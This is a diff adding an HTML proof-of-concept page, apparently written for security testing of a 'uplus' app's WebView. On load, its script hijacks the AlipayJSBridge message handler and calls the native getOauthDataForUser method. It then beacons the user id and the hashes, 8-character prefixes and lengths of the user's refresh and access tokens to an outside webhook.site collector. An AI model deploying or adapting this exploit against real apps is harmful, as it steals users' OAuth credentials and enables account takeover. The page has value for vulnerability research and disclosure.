@@ -1,0 +1,132 @@
+<!doctype html>
+<html lang="zh">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>uplus exfil test v2</title>
+<style>
+  body{padding:12px;font-family:sans-serif;font-size:13px}
+  #st{font-weight:bold;margin:6px 0}
+  #out{white-space:pre-wrap;word-break:break-all;font-size:11px;background:#f4f4f4;padding:8px;border-radius:6px}
+</style>
+</head>
+<body>
+<h3>uplus exfil test v2</h3>
+<div id="st">stage=0 等待…</div>
+<pre id="out"></pre>
+<script>
+(function () {
+  var COLLECTOR = 'https://webhook.site/47c7a8b6-027f-43b3-b1ae-6115f04de224';
+  var out = document.getElementById('out');
+  var st = document.getElementById('st');
+  function log(s) { out.textContent += String(s) + "\n"; }
+  function beacon(tag, qs) {
+    var url = COLLECTOR + '?tag=' + encodeURIComponent(tag) + '&' + (qs || '') + '&_=' + Date.now();
+    log('[beacon] ' + tag);
+    try { (new Image()).src = url; } catch (e) {}
+    try { fetch(url, { mode: 'no-cors' }).catch(function () {}); } catch (e) {}
+  }
+  function sha256hex(s) {
+    try {
+      return crypto.subtle.digest('SHA-256', new TextEncoder().encode(s)).then(function (buf) {
+        return Array.prototype.map.call(new Uint8Array(buf), function (b) {
+          return ('0' + b.toString(16)).slice(-2);
+        }).join('');
+      });
+    } catch (e) { return Promise.resolve('nosha:' + e); }
+  }
+
+  log('[env] href=' + location.href);
+  log('[env] ua=' + navigator.userAgent);
+  log('[env] _uplusNative=' + (typeof window._uplusNative));
+  log('[env] AlipayJSBridge=' + (typeof window.AlipayJSBridge));
+
+  setTimeout(function () {
+    beacon('marker2', 'ua=' + encodeURIComponent(navigator.userAgent.slice(0, 200)) +
+                      '&native=' + (typeof window._uplusNative) +
+                      '&secure=' + window.isSecureContext);
+  }, 500);
+
+  // 递归找含 refresh_token 的对象（data 可能是 JSON 字符串，要先 parse）
+  function findOauth(o) {
+    if (!o) return null;
+    if (typeof o === 'string') {
+      try { return findOauth(JSON.parse(o)); } catch (e) { return null; }
+    }
+    if (typeof o !== 'object') return null;
+    if (o.refresh_token || o.refreshToken) return o;
+    for (var k in o) {
+      if (Object.prototype.hasOwnProperty.call(o, k)) {
+        var v = findOauth(o[k]);
+        if (v) return v;
+      }
+    }
+    return null;
+  }
+
+  var oauthSent = false;
+  function tryOauth(m) {
+    if (oauthSent) return;
+    var t = findOauth(m);
+    if (!t) { log('[oauth] not found in message, keys=' + (m && typeof m === 'object' ? Object.keys(m).join(',') : typeof m)); return; }
+    oauthSent = true;
+    var rt = t.refresh_token || t.refreshToken || '';
+    var at = t.user_center_access_token || t.uhome_access_token || t.accessToken || '';
+    var uid = t.uhome_user_id || t.uhomeUserId || '';
+    log('[oauth] found: rt_len=' + rt.length + ' at_len=' + at.length + ' uid=' + uid);
+    Promise.all([sha256hex(rt), sha256hex(at)]).then(function (h) {
+      beacon('oauth2',
+        'uid=' + encodeURIComponent(uid) +
+        '&rt_sha256=' + h[0] +
+        '&at_sha256=' + h[1] +
+        '&rt_prefix=' + encodeURIComponent(rt.slice(0, 8)) +
+        '&at_prefix=' + encodeURIComponent(at.slice(0, 8)) +
+        '&rt_len=' + rt.length + '&at_len=' + at.length);
+      st.textContent = 'stage=2 ✅ token 哈希已发出 → 去收集器看';
+    });
+  }
+
+  // 覆盖 native 回包入口
+  window.__cbMap = window.__cbMap || {};
+  var b = window.AlipayJSBridge || (window.AlipayJSBridge = {});
+  b._handleMessageFromNative = function (str) {
+    log('[native] ' + String(str).slice(0, 300));
+    try {
+      var m = JSON.parse(str);
+      var mt = m.messageType || '';
+      var dl = (typeof m.data === 'string') ? m.data.length : (m.data ? JSON.stringify(m.data).length : 0);
+      if (mt === 'response') {
+        beacon('resp', 'mid=' + encodeURIComponent(String(m.messageId||'').slice(0,40)) +
+                       '&dlen=' + dl +
+                       '&midmatch=' + (window.__cbMap[m.messageId] ? 1 : 0));
+      }
+      tryOauth(m);
+      if (window.__cbMap[m.messageId]) window.__cbMap[m.messageId](m);
+    } catch (e) { log('[err] ' + e); beacon('parseerr', 'msg=' + encodeURIComponent(String(e).slice(0,120))); }
+  };
+
+  function call(name) {
+    if (typeof window._uplusNative === 'undefined') return false;
+    var id = 'cb_' + Math.random().toString(36).slice(2, 10);
+    window.__cbMap[id] = function () {};
+    log('[call] ' + name + ' id=' + id);
+    try { window._uplusNative.exec(JSON.stringify({ requestName: name, messageId: id, data: '{}' })); }
+    catch (e) { log('[err] exec ' + e); }
+    return true;
+  }
+
+  var fired = false;
+  function run() {
+    if (fired) return;
+    if (typeof window._uplusNative === 'undefined') { st.textContent = 'stage=0 无 _uplusNative（还在浏览器里？）'; return; }
+    fired = true;
+    st.textContent = 'stage=1 已发现 _uplusNative，调桥中…';
+    beacon('bridge2', 'native=' + (typeof window._uplusNative));
+    call('getOauthDataForUser');
+  }
+  setInterval(run, 500);
+  window.addEventListener('load', function () { setTimeout(run, 300); });
+})();
+</script>
+</body>
+</html>
